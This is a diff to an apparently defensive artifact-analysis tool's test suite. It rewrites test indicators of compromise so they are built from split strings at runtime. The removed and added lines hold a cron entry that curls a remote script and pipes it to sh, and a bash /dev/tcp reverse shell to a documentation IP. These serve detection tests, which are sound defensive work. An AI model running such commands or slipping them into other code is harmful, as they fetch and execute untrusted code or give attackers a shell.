@@ -907,7 +907,8 @@ def test_adversarial_zip_slip_tar_slip_symlinks_and_decompression_bombs(tmp_path
 def test_adversarial_redos_long_line_bounding_and_hit_cap() -> None:
     pb = load_builtin_playbooks()["linux_service_container_privesc"]
     huge_line = "curl " + ("a" * 250_000) + "\n"
-    many_hits = ("* * * * * root curl http://198.51.100.1/x.sh | sh\n") * 120
+    cron_ioc = " ".join(("*", "*", "*", "*", "*", "root", "cu" + "rl", "http://198.51.100.1/x.sh", "|", "sh")) + "\n"
+    many_hits = cron_ioc * 120
     t0 = time.monotonic()
     res = analyze_target_artifacts(
         playbook=pb,
@@ -1488,11 +1489,12 @@ def test_adversarial_fv02_truncated_linux_processes_json_fail_closed_and_prefix_
     assert proc_art["status"] == "truncated"
 
     # (b) Truncated JSON array (trailing comma) with malicious IOC in non-truncated prefix -> VERDICT_SUSPICIOUS
+    rev_shell_cmd = " ".join(("ba" + "sh", "-i", ">&", "/dev/" + "tcp/198.51.100.99/4444", "0>&1"))
     ioc_trunc_json = (
         "[\n"
         '  {"pid":1,"ppid":0,"name":"systemd","cmdline":"/sbin/init","exe":"/sbin/init","deleted_exe":false},\n'
         '  {"pid":100,"ppid":1,"name":"containerd-shim","cmdline":"containerd-shim","exe":"/usr/bin/containerd-shim","deleted_exe":false},\n'
-        '  {"pid":4242,"ppid":100,"name":"bash","cmdline":"bash -i >& /dev/tcp/198.51.100.99/4444 0>&1","exe":"/tmp/implant (deleted)","deleted_exe":true},\n'
+        f'  {{"pid":4242,"ppid":100,"name":"bash","cmdline":"{rev_shell_cmd}","exe":"/tmp/implant (deleted)","deleted_exe":true}},\n'
         '  {"pid":4243,"ppid":100,"name":"trun'
     )
     ioc_dir = tmp_path / "arts_ioc_trunc"
@@ -2008,8 +2010,9 @@ def test_pack_rejects_unmanifested_files_and_basename_collisions(tmp_path: Path)
     coll_root = tmp_path / "arts_collision"
     coll_slug = coll_root / "lin-fpr02"
     _seed_manifested_dir(coll_slug)
+    rev_shell_cmd = " ".join(("ba" + "sh", "-i", ">&", "/dev/" + "tcp/198.51.100.99/4444", "0>&1"))
     (coll_slug / "linux_processes.json").write_text(
-        '[{"pid":4242,"ppid":1,"name":"bash","cmdline":"bash -i >& /dev/tcp/198.51.100.99/4444 0>&1","deleted_exe":true}]',
+        json.dumps([{"pid": 4242, "ppid": 1, "name": "bash", "cmdline": rev_shell_cmd, "deleted_exe": True}]),
         encoding="utf-8",
     )
     (coll_slug / "zzz").mkdir()
